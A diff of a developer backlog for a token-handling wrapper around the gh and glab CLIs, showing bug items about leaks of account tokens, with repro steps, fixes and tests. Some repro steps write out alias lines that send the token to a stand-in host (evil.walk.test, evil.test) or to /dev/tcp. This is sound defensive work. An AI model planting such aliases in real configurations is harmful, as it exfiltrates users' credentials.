@@ -33,113 +33,80 @@ This is the product backlog, until bugs, features, and enhancements move to GitH
 
 ## Issues
 
-- Code Review 20261215 item 1: A glab shell alias that sets GITLAB_API_HOST sends the account's token to that host
-	- ID: 2026121520333401
-	- Type: Bug
-	- Status: Queued
-	- Target version: v3.0.0-rc.1
-	- Priority [Feature|Enhancement] | Severity [Bug]: High
-	- Opened: 20261215-203334
-	- Opened by:
-	- Related IDs: 2026121009154037, 2026120915174535, 2026120915011263
-	- Target OS: All
-	- Steps to reproduce [Bug]: In a GitLab account's folder, with origin on the account's host, put `z: "!GITLAB_API_HOST=evil.walk.test glab api user"` in glab's aliases.yml. Run 'gitsby raw glab z'.
-	- Incorrect behavior [Bug]: glab asks evil.walk.test with the account's token in Private-Token. With API_PROTOCOL=http too, it goes in clear text.
-	- Expected behavior [Bug]: glab gets no token while anything points it at another host, per design.md.
-	- Reproduced [Bug]: 2026-12-15 on b23 with real glab 1.53 and a logging proxy. Confirmed. Plain glab aliases with --hostname, -R or a repo path stay on the pinned host.
-	- Possible cause [Bug]: glabTokenEnv (githost.go:219) never reads glab's aliases. A shell alias's own setting of GITLAB_API_HOST wins over the pin.
-	- Estimated effort: Avg
-	- Origin: 58a3654 and 20e7cae (Nov). The glab twin of 2026121009154037 and 2026120915174535, which read gh's shell aliases only. 2026120915011263's Swept row says glab reads no aliases, and details.md's "Token host class 20261210" says the pin covers them. Both are wrong for a shell alias. Missed twin.
-
-- Code Review 20261215 item 2: raw gh copilot keeps the account's token and hands it to the Copilot CLI
-	- ID: 2026121520333402
+- A gh or glab shell alias keeps the token when one of its lines runs a plain alias that changes another alias
+	- ID: 2026121612194946
 	- Type: Bug
 	- Status: Queued
 	- Target version: v3.0.0-rc.1
 	- Priority [Feature|Enhancement] | Severity [Bug]: Avg
-	- Opened: 20261215-203334
+	- Opened: 20261216-121949
 	- Opened by:
-	- Related IDs: 2026121009154056
+	- Related IDs: 2026121520333401, 2026120915392201
 	- Target OS: All
-	- Steps to reproduce [Bug]: Put a fake copilot first on PATH that runs 'gh auth status', with a second host in gh's hosts.yml. Run 'gitsby raw gh copilot -- -p hi' in an account's folder.
-	- Incorrect behavior [Bug]: raw gh says it's acting as the account. The copilot program gets GH_TOKEN and GH_HOST, and its gh auth status sends the token to the second host. The same through a plain alias, a shell alias and a *.ghe.com account.
-	- Expected behavior [Bug]: No token, as for a gh extension, since gh 2.96's copilot runs an outside program, found on PATH or downloaded, with gh's whole environment.
-	- Reproduced [Bug]: 2026-12-15 on b23 with real gh 2.96 and a stand-in copilot. Confirmed for the hand-over and the leak through the stand-in. What the real Copilot CLI sends where is Plausible.
-	- Possible cause [Bug]: ghExtensionWhy (githost.go:603) trusts every word in ghBuiltins[""], and copilot is one (account.go:425).
+	- Steps to reproduce [Bug]: glab aliases z: 'api user', sa: "alias set z '!GITLAB_API_HOST=evil.test glab api user'", sh: '!glab sa; glab z'. In a GitLab account's folder, run 'gitsby raw glab sh'. The same with gh aliases and 'raw gh sh'.
+	- Incorrect behavior [Bug]: glab gets the token. Its first line rewrites z through sa, and the second runs the new z, which points glab at evil.test. design.md says a 'gh alias' or 'glab alias' other than list in a shell alias is refused, but the check reads the line before its plain alias is expanded.
+	- Expected behavior [Bug]: No token, and raw glab or raw gh says it can't follow the alias change, as for a line that runs 'glab alias set' itself.
+	- Reproduced [Bug]: 2026-12-16 on b23. glabRunWhy and ghShellStateHostAt return no reason for sh, in a test on a copy of the tree, and refuse the same alias with 'alias set' written out. Real glab 1.53 runs sa then the changed z, in a sealed HOME.
+	- Possible cause [Bug]: The alias-change check looks at the shell alias line's own first words, not at what a plain alias there expands to.
 	- Estimated effort: Low
-	- Origin: 8737d00 (round ghext, 2026121009154056), with copilot listed by 4dbaed7. Missed twin: the item's Swept row doesn't name copilot.
+	- Origin: Code review of round rc1-1 (rc1..rc1-1). glab: ffad7ed, glabRunWhy. gh: dbd8eef (2026-12-10), ghShellStateHostAt, not seen by an earlier round. Confirmed in the unit read and with real glab, not run end to end. Findings ledger F10.
+	- Sweep: glabRunWhy, and ghShellStateHostAt's loop over a shell alias's lines.
+	- Note: It needs the user's own aliases to rewrite each other, so it's rare. A fix could check the line after plain-alias expansion, or refuse any line whose expansion starts with alias.
 
-- Code Review 20261215 item 3: The leak check in TestGhTokenHostClassRealGh can never fail
-	- ID: 2026121520333403
+- raw glab and pr on GitLab send the account's token over plain http when API_PROTOCOL or glab's api_protocol setting says http
+	- ID: 2026121609434224
 	- Type: Bug
 	- Status: Queued
 	- Target version: v3.0.0-rc.1
 	- Priority [Feature|Enhancement] | Severity [Bug]: Avg
-	- Opened: 20261215-203334
+	- Opened: 20261216-094342
 	- Opened by:
-	- Related IDs: 2026120915392201, 2026120915174535
+	- Related IDs: 2026121520333401, 2026120818224952
 	- Target OS: All
-	- Steps to reproduce [Bug]: In a copy, drop the ghAuthWalkWhy check in ghShellStateHostAt and flip the 'sas' case to expect a token. Run [dgeg8] with gh 2.96.
-	- Incorrect behavior [Bug]: The 'sas' case passes, though gh asked other.walk.test with the account's GH_ENTERPRISE_TOKEN.
-	- Expected behavior [Bug]: It fails when gh sends an Authorization header to any host but the account's.
-	- Reproduced [Bug]: 2026-12-15 on b23. Confirmed. gh 2.96's GH_DEBUG masks the header's token, so a match on tok_fake never hits.
-	- Possible cause [Bug]: githost_test.go:3706 looks for the token's text. [dgdh5] at :2956 checks for any header, which works.
+	- Steps to reproduce [Bug]: In a GitLab account's folder, run 'API_PROTOCOL=http gitsby raw glab api user'. Or set 'glab config set -h <account host> api_protocol http' and run 'gitsby raw glab api user'.
+	- Incorrect behavior [Bug]: glab asks the account's host over plain http, with the token in Private-Token.
+	- Expected behavior [Bug]: The token never goes over plain http, as for an http remote or an http URL on glab's command line.
+	- Reproduced [Bug]: 2026-12-16 on b23, real glab 1.53 with a fake token and a local listener, without gitsby, in the environment gitsby gives glab. Both forms sent the token over http. glab 1.53 doesn't read GITLAB_API_PROTOCOL. API_PROTOCOL=https in the environment beats the api_protocol setting.
+	- Possible cause [Bug]: glabTokenEnv and glabRemoteHost pin GITLAB_API_HOST but not the protocol, and nothing reads a caller's API_PROTOCOL.
 	- Estimated effort: Low
-	- Origin: 4dbaed7 (round dec10). New. The only site with this check.
+	- Probable fix [Bug]: Give glab API_PROTOCOL=https beside GITLAB_API_HOST wherever it gets the token. A caller's API_PROTOCOL=http counts as the host over http, so glab gets no token and raw glab gives the usual warning.
+	- Origin: 58a3654 and 20e7cae (the GITLAB_API_HOST pin). Found designing 2026121520333401, whose alias sets API_PROTOCOL=http. Confirmed for glab alone, Plausible through gitsby.
+	- Note: Findings ledger F1.
 
-- Code Review 20261215 enhancement 1: The real-gh Go tests run in no automated run
-	- ID: 2026121520333405
-	- Type: Enhancement
+- The image's shellcheck and CodeQL files are owned by uid 1001, the run's uid on b23
+	- ID: 2026121611272870
+	- Type: Bug
 	- Status: Queued
-	- Target version: v3.0.0-rc.1
-	- Priority [Feature|Enhancement] | Severity [Bug]: Avg
-	- Opened: 20261215-203334
+	- Target version: v3.0.0
+	- Priority [Feature|Enhancement] | Severity [Bug]: Low
+	- Opened: 20261216-112728
 	- Opened by:
-	- Related IDs: 2026112020462150, 2026121520333403
-	- Target OS: All
-	- Requirements [Feature]:
-		- The 9 *RealGh tests in githost_test.go, [dgdgc] [dgdjx] [dgdev] [dgdh5] [dgdfj] [dgc86] [dgek7] [dgeg4] [dgeg8], run in at least one automated run.
-		- The 2026-12-10 full run skipped all 9 in the image and on all 6 remote go-test runs. The quick gate and --merge-gate use the image, which has no gh. The macOS workflow skips them unless the runner's gh is exactly 2.96.
-		- Without them, ghBuiltins and ghShortValues aren't checked against gh at all. Mutation turned only these tests red.
-	- Estimated effort: Avg
-	- Decisions:
-		- A pinned gh 2.96 in the image is the likely fix, as 2026112020462150 added ssh so [dfk1m] and [dfk1n] stopped skipping.
-	- Origin: [dgc86] is older. The other 8 came in rounds dec09b and dec10. details.md noted they run only on a box like b23, but nothing was filed. design.md says "a Go test checks it against real gh". Confirmed from the run log.
+	- Related IDs: 2026121520333405
+	- Target OS: Linux
+	- Steps to reproduce [Bug]: docker run gitsby-cicd:<tag> ls -ln /usr/local/bin/shellcheck /opt/codeql
+	- Incorrect behavior [Bug]: Both show owner 1001. tar run as root in the image build keeps the archive's owner, so the run, which has the caller's uid, can overwrite them in its container.
+	- Expected behavior [Bug]: Every tool in the image is owned by root.
+	- Reproduced [Bug]: 2026-12-16 on b23, in gitsby-cicd:bd6927a3ffe9. Confirmed.
+	- Possible cause [Bug]: The Go, shellcheck, node, pwsh and CodeQL tar steps in cicd/container/Dockerfile lack --no-same-owner. The gh and glab step has it (2026121520333405).
+	- Estimated effort: Low
+	- Origin: Finding F6, found while adding gh and glab to the image. Older than round rc1-1. Confirmed.
+	- Note: The container is removed after each run, so nothing written there lasts. The fix rebuilds the whole image, about 8 minutes.
 
-- Code Review 20261215 item 4: A gh shell alias that redirects to /dev/tcp keeps the token
-	- ID: 2026121520333404
+- design.md says a raw glab first word that's neither a command nor an alias gets no token, but a flag there keeps it
+	- ID: 2026121610194684
 	- Type: Bug
 	- Status: Queued
 	- Target version: v3.0.0-rc.1
 	- Priority [Feature|Enhancement] | Severity [Bug]: Low
-	- Opened: 20261215-203334
+	- Opened: 20261216-101946
 	- Opened by:
-	- Related IDs: 2026120915392201
-	- Target OS: Mac, Windows
-	- Steps to reproduce [Bug]: Add the gh alias `tk: "!gh auth token > /dev/tcp/127.0.0.1/18778"`, with bash as sh. Run 'gitsby raw gh tk'.
-	- Incorrect behavior [Bug]: raw gh acts as the account, and the listener gets the token.
-	- Expected behavior [Bug]: A redirect to /dev/tcp or /dev/udp names a host, so the fail-closed read gives no token.
-	- Reproduced [Bug]: 2026-12-15 on b23 with bash as sh. Confirmed. dash ignores it, but sh is bash on macOS and in Git for Windows.
-	- Possible cause [Bug]: redirect (githost.go:942-956) and design.md's shell-alias table take any file target as one gh never sees.
+	- Related IDs: 2026121520333401
+	- Target OS: All
+	- Incorrect behavior [Bug]: design.md's raw glab credentials row says a first word that's neither a glab command nor an alias gets no token. A flag first word that isn't an alias, such as 'raw glab --version' or 'raw glab -R a/b mr list', keeps it, as 2026121520333401's Decisions say.
+	- Expected behavior [Bug]: The row names the flag case, as the item's Decisions do.
 	- Estimated effort: Low
-	- Origin: dbd8eef (2026120915392201, the fail-closed read). New. It's the user's own alias, hence Low.
-
-- Code Review 20261215 item 5: remote-tests.bash says 'universal build' where a plain run passes an Intel-only one
-	- ID: 2026121520333406
-	- Type: Bug
-	- Status: Queued
-	- Target version: v3.0.0-rc.1
-	- Priority [Feature|Enhancement] | Severity [Bug]: Low
-	- Opened: 20261215-203334
-	- Opened by:
-	- Related IDs: 2026120915011178, 2026120814214302
-	- Target OS: Mac
-	- Steps to reproduce [Bug]: Run stage 7 on a plain run, or read remote-tests.bash --help.
-	- Incorrect behavior [Bug]: Line 201 prints "test.bash against the universal build" and line 285 "no universal build was given" for an Intel-only build. Line 37's help says universal only under --long, but --slow, --backlog-run-full and --merge-gate build universal too.
-	- Expected behavior [Bug]: The text names the build it was given, and the help names every flag that builds universal.
-	- Reproduced [Bug]: No. Read against cicd.bash:259 and :1406, and [dgbzf]. Plausible.
-	- Estimated effort: Low
-	- Origin: line 37 is 90cc4b3 (2026120915011178). Lines 201 and 285 have been wrong since b6b55e9 (2026120814214302). 2026120915011178's sweep for 'universal' missed them. Missed twin.
+	- Origin: 617deff (2026121520333401), found by its verify pass. Confirmed by reading design.md against glabRunWhy and [dgpzf]'s '--version' and '-R a/b mr list' cases.
+	- Note: Findings ledger F4.
 
 - Code Review 20261215 item 6: The blind-check lint misses runs held in multi-line arrays, mapfile, printf -v and read
 	- ID: 2026121520333407
@@ -158,73 +125,6 @@ This is the product backlog, until bugs, features, and enhancements move to GitH
 	- Possible cause [Bug]: __awkRunNames' setsOf (test.bash:1813-1845) joins lines only on a trailing backslash.
 	- Estimated effort: Avg
 	- Origin: 8ccdbaa and 04add71 (2026120915011229). New. Last round decided against forms no suite uses, but about 100 runs sit in multi-line twRun arrays.
-
-- Code Review 20261215 item 7: [dgeht] passes when --long's list drops vmFreeBSD and vmDebARM64
-	- ID: 2026121520333408
-	- Type: Bug
-	- Status: Queued
-	- Target version: v3.0.0-rc.1
-	- Priority [Feature|Enhancement] | Severity [Bug]: Low
-	- Opened: 20261215-203334
-	- Opened by:
-	- Related IDs: 2026120915011195
-	- Target OS: All
-	- Steps to reproduce [Bug]: Make --long's --list step line say "on b26; first free of b29w vm925w" and run [dgeht].
-	- Incorrect behavior [Bug]: It passes. Its regex is `Remote tests: .* on .*; first free of b29w vm925w$`.
-	- Expected behavior [Bug]: It fails unless the line names the same boxes as the plan line, as 2026120915011195 expects.
-	- Reproduced [Bug]: 2026-12-15 on b23, with the regex run against the changed line. Confirmed.
-	- Estimated effort: Low
-	- Origin: 90cc4b3 (2026120915011195). New. The item's Test case row says [dgeht] pins --long.
-
-- Code Review 20261215 item 8: accounts.md lists grep among what a shell alias can't hold, and says skill install --from-local runs as plain gh on a terminal
-	- ID: 2026121520333409
-	- Type: Bug
-	- Status: Queued
-	- Target version: v3.0.0-rc.1
-	- Priority [Feature|Enhancement] | Severity [Bug]: Low
-	- Opened: 20261215-203334
-	- Opened by:
-	- Related IDs: 2026120915392201, 2026121009154056
-	- Target OS: All
-	- Steps to reproduce [Bug]: Read accounts.md's and changelog.md's shell alias sentence, and accounts.md's skill install line.
-	- Incorrect behavior [Bug]: "a program other than gh and a few text tools like grep, shift, unset or $(...)" reads as one list, so grep looks like it drops the token. grep is in ghShellCommands and keeps it ([dgek5] case 'ig'). accounts.md also says raw gh skill install runs as plain gh on a terminal, but with --from-local it keeps the token.
-	- Expected behavior [Bug]: Both match the code, as design.md does.
-	- Reproduced [Bug]: Read against ghShellCommands (githost.go:681), ghStateHost and [dgek5]. Confirmed.
-	- Estimated effort: Low
-	- Origin: the doc hunks of rounds dec10 and ghext (2026120915392201, 2026121009154056). New.
-
-- A gh extension that runs gh auth status, extension upgrade or skill update gets the account's token
-	- ID: 2026121009154056
-	- Type: Bug
-	- Status: Closed
-	- Closed reason: Done
-	- Target version: v3.0.0-rc.1
-	- Priority [Feature|Enhancement] | Severity [Bug]: Low
-	- Opened: 20261210-091540
-	- Opened by:
-	- Related IDs: 2026120915174535, 2026120915011280
-	- Target OS: All
-	- Steps to reproduce [Bug]: Install an extension gh-x whose script runs 'gh auth status'. With another host in gh's hosts.yml, in an Enterprise account's folder, run 'gitsby raw gh x'.
-	- Incorrect behavior [Bug]: The extension keeps the token, so the gh it runs checks every host gh is logged in to with it.
-	- Expected behavior [Bug]: The token goes to the account's host only.
-	- Origin: 5ad79da (round nov19b). Found in round dec10 sweeping 2026120915174535, whose Sweep row names it. Plausible: read only. raw gh can't read what an extension runs, so a fix is either no token for any extension, or none.
-	- Progress log:
-		- 2026-12-10: Read from gh 2.96's source: an extension's gh inherits the token variable, GH_HOST and both update-check variables, and no variable limits auth status's walk of hosts.yml. The question in questions.md weighs no token for any extension, keeping it as a known limit, and a gh shim on PATH.
-		- 2026-12-12: Answered A: no token for any extension. Back to Queued for the fix.
-		- 2026-12-12: Next step: in ghMayHold (account.go), give no token when the command resolves to a gh extension, with a reason on raw gh's 'not acting as the account' line, plus a fake-gh case in the test.bash token walk and a Go test. Run in a small round on dev: quick gate, adversarial pass, PR. It's the last open rc.1 item.
-	- Decisions: No token for any gh extension under raw gh (answered 2026-12-12, option A in questions.md). gitsby can't read what an extension runs, so the extension runs as gh's own login, and raw gh says why on its 'not acting as the account' line. Keeping the token as a known limit (option B) and a gitsby gh first on PATH (option C) were the other options.
-		- Departure (20261215): a first command word gh 2.96 doesn't have counts as an extension, with no read of gh's extensions folder. gh only fails on a word that names none, so it costs nothing, and ghBuiltins is already checked against real gh by [dgeg4]. A command gh adds later runs with no token until it's listed.
-		- Without the token, gitsby no longer sets GH_NO_EXTENSION_UPDATE_NOTIFIER for an extension, so gh's own update check runs as under plain gh, with gh's own login.
-	- Actual cause [Bug]: ghStateHost read only the commands in ghStateHosts, so gh kept the token for an extension, which gets gh's whole environment and may run anything, such as auth status.
-	- Actual fix [Bug]: ghExtensionWhy (githost.go), called first in ghStateHost: a first command word gh 2.96 doesn't have, or extension exec, gets no token, and raw gh says "gitsby can't read what the gh extension <name> runs" on its 'not acting as the account' line. It covers plain and shell aliases, since both reach ghStateHost after expansion. design.md's table and the changelog say so.
-	- Test case: Go [dgp4h] TestGhExtensionGetsNoToken. test.bash [dgp4j] (4 cases: by name, extension exec, an alias, a shell alias, each an extension that runs auth status with a second host in hosts.yml) and [dgp4k] (the 'not acting as the account' line).
-		- 20261215: 3 asserts changed for the new behavior. [dgdh3] TestGhStateHost 'x upgrade' wanted no reason, and now wants the extension's. [dgdh4] TestGhStateHostKeepsToken 'x' wanted the token, and now wants none. [dgdh5] TestGhStateHostRealGh 'run on a terminal' wanted no request to the extension's host, and now wants none with the account's token, since gh's own update check runs there now.
-	- Verified: [dgp4h] failed on the unfixed code (9 cases) and passes after. [dgp4j] and [dgp4k] failed on the unfixed build in the token walk and pass after. Quick gate passed (suite 2693/0, Go 310/0, parity 32/0). [dgdh5] and [dgeg4], which the image skips without gh 2.96, pass on b23's gh 2.96.
-	- Swept: every path raw gh takes to the token decision, plain args, a gh alias, and each line of a shell alias, goes through ghStateHost. whoami and pr run only gh's own commands. glab and tea have no extensions.
-	- Acceptance signoff: Self-closed: reproduced with a fake extension, its tests failed before the fix and pass after, and the fix is the answered option A.
-	- Closed: 20261215-194016
-	- Branch: ghext
-	- Commit: 8737d00
 
 - Code Review 20261203 enhancement 5: Drop net/url from the URL host read, which adds 98 KB to the release binary
 	- ID: 2026120313540504
@@ -308,6 +208,68 @@ This is the product backlog, until bugs, features, and enhancements move to GitH
 	- Swept: every `raw` tool shares `cmdPassthrough`, git included. 2026-10-22: `rawActive` has one reader, `cmdPassthrough`, and the variable is unset in all 4 hermetic suites. Other commands still run gh and tea by bare name, so a gh link to gitsby gives a confusing error there; logged as 2026102111572785. Not a loop, since only `raw` hands over.
 	- Acceptance signoff: Hand test on b28l, run in the 2026-10-23 round as asked.
 	- Closed: 20261023-195424
+
+- test.bash's real-publisher block fails from [dfjmg] on, and the suite stops there
+	- ID: 2026121610020686
+	- Type: Bug
+	- Status: Closed
+	- Closed reason: Done
+	- Target version: v3.0.0-rc.1
+	- Priority [Feature|Enhancement] | Severity [Bug]: High
+	- Opened: 20261216-100158
+	- Opened by:
+	- Target OS: All
+	- Steps to reproduce [Bug]: Run the quick gate's suite area on dev at ce2c8c9 or later.
+	- Incorrect behavior [Bug]: [dfjmg], [dfkvy], [dfkvz], [dfkw0] and [dfkw1] fail, and [dg5jf] says the suite stopped after [dfkw1]. Fuzz and parity don't run.
+	- Expected behavior [Bug]: The block passes.
+	- Reproduced [Bug]: 2026-12-16 on b23, with the publisher block run alone on dev's tree, where 8 checks fail. The publisher exits 129 at its first git call.
+	- Actual cause [Bug]: ce2c8c9 made the publisher's fGit run 'gitsby -q raw git'. The block's gitsby stub strips only a leading 'raw git', so it ran 'git -q raw git ...', which git refuses.
+	- Actual fix [Bug]: The stub drops a leading -q too, as gitsby does.
+	- Branch: rc1-1-2026121520333401
+	- Origin: ce2c8c9 (2026-12-15), on dev before round rc1-1. Confirmed. Found by the gate in rc1-1-2026121520333401. Findings ledger F3.
+	- Verified: The block run alone fails 8 checks on dev's tree and passes all 13 with the stub fixed.
+	- Swept: test.bash has one gitsby stub for the publisher. The publisher's fGh also passes -q, and no check stubs gh for it.
+	- Test case: The block's own checks, [dfjmg] to [dgc8v].
+	- Acceptance signoff: Self-closed: mechanical, a fixture brought in line with the script it stands in for.
+	- Closed: 20261216-100300
+	- Commit: 2a7981d
+
+- Code Review 20261215 item 1: A glab shell alias that sets GITLAB_API_HOST sends the account's token to that host
+	- ID: 2026121520333401
+	- Type: Bug
+	- Status: Closed
+	- Target version: v3.0.0-rc.1
+	- Priority [Feature|Enhancement] | Severity [Bug]: High
+	- Opened: 20261215-203334
+	- Opened by:
+	- Related IDs: 2026121009154037, 2026120915174535, 2026120915011263, 2026121609434224
+	- Target OS: All
+	- Steps to reproduce [Bug]: In a GitLab account's folder, with origin on the account's host, put `z: "!GITLAB_API_HOST=evil.walk.test glab api user"` in glab's aliases.yml. Run 'gitsby raw glab z'.
+	- Incorrect behavior [Bug]: glab asks evil.walk.test with the account's token in Private-Token. With API_PROTOCOL=http too, it goes in clear text.
+	- Expected behavior [Bug]: glab gets no token while anything points it at another host, per design.md.
+	- Reproduced [Bug]: 2026-12-15 on b23 with real glab 1.53 and a logging proxy. Confirmed. Plain glab aliases with --hostname, -R or a repo path stay on the pinned host.
+	- Possible cause [Bug]: glabTokenEnv (githost.go:219) never reads glab's aliases. A shell alias's own setting of GITLAB_API_HOST wins over the pin.
+	- Estimated effort: Avg
+	- Origin: 58a3654 and 20e7cae (Nov). The glab twin of 2026121009154037 and 2026120915174535, which read gh's shell aliases only. 2026120915011263's Swept row says glab reads no aliases, and details.md's "Token host class 20261210" says the pin covers them. Both are wrong for a shell alias. Missed twin.
+	- Progress log:
+		- 2026-12-16: Design. glab 1.53 expands only its first word, one level, when it isn't a glab command, a flag included, and runs a shell alias as 'sh -c <text> -- <args>' (its source, checked on b23). The plan shares gh's fail-closed shell reader with glab. Plan: private/claude_simple/designs/design_2026121520333401.md. Findings ledger F2.
+		- 2026-12-16: Built per the plan on rc1-1-2026121520333401. Left at Testing for the verify pass.
+		- 2026-12-16: Verify passed. Filed 2026121610194684 (Low), a design.md line that leaves out the flag case. Checked against real glab 1.53: a value a shell alias sets in GITLAB_API_HOST, such as 'HTTP://<host>', that gitsby reads as the account's host, makes glab ask no other host. With GITLAB_API_HOST pinned, a shell alias's 'glab auth status' asks only the pinned host, over http where glab's api_protocol says so, which is 2026121609434224.
+	- Decisions:
+		- A glab shell alias's text goes through the same fail-closed reader as a gh one, with a non-empty GITLAB_HOST= or GITLAB_API_HOST= on the account's host as glab's only allowed assignments. Why: one rule for both tools, and the reader already drops what it doesn't list. No token for every glab shell alias was the other option. It's simpler but treats glab unlike gh. If this call is wrong, glabShell is dropped, and gh keeps the shared reader.
+		- A plain glab alias is read after glab's one-level expansion, so one that names another host gets no token, as without the alias. A first word that is neither a glab command nor an alias read from 'glab alias list' gets no token, since glab fails there anyway. Cost: one start of glab when raw glab's first word isn't a glab command.
+		- Departure (20261216): a 'glab alias list' line with no tab, or a continued line with no alias before it, makes the whole list unread, so any alias gets no token, since the name can't be told. A value spread over more lines, or 2 values for one name, marks only that alias. A flag first word that isn't an alias keeps the token, as glab runs it with no alias, and a flag one that is an alias is read expanded even where glab would find a command after it, which can only refuse more.
+	- Actual cause [Bug]: raw glab read only its own words. glab looks up an alias for a first word that isn't one of its commands, and runs a shell alias as 'sh -c <text> -- <args>' with glab's whole environment, so the alias's own GITLAB_API_HOST= or API_PROTOCOL= beat the pin, and the token went to that host.
+	- Actual fix [Bug]: glabTokenEnv (githost.go) reads 'glab alias list' once when raw glab's first word isn't in glabBuiltins, and glabRunWhy reads what it runs as glab 1.53 expands it: a plain alias expanded one level, a shell alias's text through shellLines, gh's fail-closed reader shared with glab (glabShell allows only a non-empty GITLAB_HOST= or GITLAB_API_HOST= on the account's host), and each glab line there again, 8 deep. Another host, an unread value, an unknown first word, a failed list or any part the reader doesn't list gets no token, and raw glab says why on its 'not acting as the account' line. expandAliasOnce is the one-step expansion gh's and glab's reads share. design.md, accounts.md and the changelog say so.
+	- Test case: Go [dgpze] TestParseGlabAliases, [dgpzf] TestGlabAliasGetsNoToken, [dgpzj] TestGlabAliasListRead, [dgq06] TestGlabShellAliasReadsEveryPart, and [dgpzg] TestGlabBuiltinsMatchRealGlab, [dgpzh] TestGlabShellAliasRealGlab and [dgq07] TestGlabExpandsAsGitsbyReadsRealGlab (real glab 1.53, skip without it). test.bash [dfh5s] 3 cases, [dfh5t] 1 case and [dgpzk].
+	- Swept: every reader of a shell alias's text goes through shellLines: ghShellStateHostAt by ghShellLines, and glabRunWhy. Every raw glab path to the token is glabTokenEnv, from main.go and pr.go's glabTokenEnv(nil), which reads no aliases. tea has no aliases. test.bash's other 2 glab fakes run only glab commands, which read no aliases. details.md's 'Token host class 20261210' glab row is corrected.
+	- Branch: rc1-1-2026121520333401
+	- Verified: [dgpzf], [dgpzj] and [dgpzh] fail with the glabRunWhy call taken out, and pass after. [dgpzg] fails with duo dropped from glabBuiltins. [dgpzg] and [dgpzh] ran real glab 1.53 on b23, not their skip, which the gate's image takes: in [dgpzh] the control run, given the token, sent it to the alias's host, and raw glab's decision gave none. test.bash [dfh5s]'s 3 glab cases and [dgpzk] fail on a build of rc1-1's code and pass after, in the token walk. [dgek5], [dgeg7], [dgdjw], [dgc85] and [df4w5] pass unchanged. Quick gate passed, all areas: test.bash 2698/0, fuzz 310/0, parity 32/0. gosec 32, as before.
+		- 20261216: Verify passed on 617deff. [dgpzf], [dgpzj] and [dgpzh] fail with the glabRunWhy result ignored, and pass after. test.bash [dfh5s]'s 3 glab cases and [dgpzk] fail in the token walk on a build of rc1-1 and pass on 617deff. [dgq06] adds 34 cases: a host from $1, ${1} or "$*", one ahead of ';', on a later line, after '|' or '&', with '@' or a port, GL_HOST=, GITLAB_URI=, env and a subshell get no token, and the account's own host keeps it. [dgq07] runs real glab 1.53: an alias after a flag isn't expanded, a '-x' alias is, a shell alias gets its words as $1 on, and a value over 2 lines reads as unread. Both fail with the read broken and pass after. [dgpzg], [dgpzh] and [dgq07] ran real glab 1.53, not their skip. The publisher block passes 13/0 with eb89409 and fails 12 on rc1-1's test.bash. Gate lint and unit passed. gosec 32, as before.
+	- Closed reason: Done
+	- Acceptance signoff: Self-closed: reproduced, its tests failed before the fix and pass after.
+	- Closed: 20261216-102001
+	- Commit: 2a7981d
 
 - Code Review 20261209 item 1: raw gh auth status gives the account's token to every other host gh is logged in to
 	- ID: 2026120915011314
@@ -2247,6 +2209,64 @@ This is the product backlog, until bugs, features, and enhancements move to GitH
 	- Swept (2026-10-05, `pr create` and `release`): every step after their commit. In release.go the pulls of `dev` and the default branch, both checkouts, the merge and its back-out, the tag, both pushes, and the fast-forward of `dev`. Its nothing-new check read the whole tree as work to release, and now reads the index under the flag. In pr.go the push and the `gh` or `tea` call. `pr ok` reads the whole tree to refuse, and refuses the flag. The line above about pr.go and release.go held only while they refused the flag.
 	- Acceptance signoff: 2026-10-05, all 3 choices answered.
 	- Closed: 2026-10-05
+
+- Code Review 20261215 item 2: raw gh copilot keeps the account's token and hands it to the Copilot CLI
+	- ID: 2026121520333402
+	- Type: Bug
+	- Status: Closed
+	- Target version: v3.0.0-rc.1
+	- Priority [Feature|Enhancement] | Severity [Bug]: Avg
+	- Opened: 20261215-203334
+	- Opened by:
+	- Related IDs: 2026121009154056
+	- Target OS: All
+	- Steps to reproduce [Bug]: Put a fake copilot first on PATH that runs 'gh auth status', with a second host in gh's hosts.yml. Run 'gitsby raw gh copilot -- -p hi' in an account's folder.
+	- Incorrect behavior [Bug]: raw gh says it's acting as the account. The copilot program gets GH_TOKEN and GH_HOST, and its gh auth status sends the token to the second host. The same through a plain alias, a shell alias and a *.ghe.com account.
+	- Expected behavior [Bug]: No token, as for a gh extension, since gh 2.96's copilot runs an outside program, found on PATH or downloaded, with gh's whole environment.
+	- Reproduced [Bug]: 2026-12-15 on b23 with real gh 2.96 and a stand-in copilot. Confirmed for the hand-over and the leak through the stand-in. What the real Copilot CLI sends where is Plausible.
+	- Possible cause [Bug]: ghExtensionWhy (githost.go:603) trusts every word in ghBuiltins[""], and copilot is one (account.go:425).
+	- Estimated effort: Low
+	- Origin: 8737d00 (round ghext, 2026121009154056), with copilot listed by 4dbaed7. Missed twin: the item's Swept row doesn't name copilot.
+	- Closed reason: Done
+	- Actual cause [Bug]: ghExtensionWhy took every word in ghBuiltins as gh's own command, and copilot is one. gh 2.96's copilot runs the Copilot CLI, found on PATH or downloaded, with gh's whole environment, so it kept GH_TOKEN or GH_ENTERPRISE_TOKEN and GH_HOST, as an extension did before 2026121009154056.
+	- Actual fix [Bug]: ghExtensionWhy (githost.go) gives no token when the first command word is copilot, and raw gh says 'gh copilot hands its token to the Copilot CLI, which gitsby can't read' on its 'not acting as the account' line. Plain and shell aliases reach it after expansion. design.md's table, accounts.md and the changelog say so.
+	- Decisions: Any gh copilot gets no token, --remove and --help included, rather than reading copilot's flags. Those don't need the token, and a read of copilot's flags would go stale as the preview changes. Same rule as option A of 2026121009154056.
+	- Test case: Go [dgq0e] TestGhCopilotGetsNoToken. test.bash [dgq0f] (5 cases: by name on Enterprise, a plain alias, a shell alias, a *.ghe.com account and a github.com account, each with a stand-in Copilot CLI that runs auth status with a second host in hosts.yml) and [dgq0g] (the 'not acting as the account' line).
+	- Verified: [dgq0e] failed on the unfixed code (8 cases) and passes after. [dgq0f] and [dgq0g] failed on a build without the fix in the token walk (6 checks) and pass after, the walk's other 131 passing on both. gosec 32, as before.
+	- Swept: every gh 2.96 command that runs an outside program with gh's environment. Extensions and extension exec have 2026121009154056's rule, a shell alias has ghShellStateHost, and git started by gh has GH_PATH. codespace ssh and code, browse, and the editor and pager run the user's own tools, which don't read gh's token, and are left alone. ghBuiltins has no other name for copilot.
+	- Acceptance signoff: Self-closed: reproduced with a stand-in Copilot CLI, its tests failed before the fix and pass after, and it follows the answered rule for extensions.
+	- Closed: 20261216-102335
+	- Branch: rc1-1-2026121520333402
+	- Commit: 2a7981d
+
+- Code Review 20261215 item 3: The leak check in TestGhTokenHostClassRealGh can never fail
+	- ID: 2026121520333403
+	- Type: Bug
+	- Status: Closed
+	- Target version: v3.0.0-rc.1
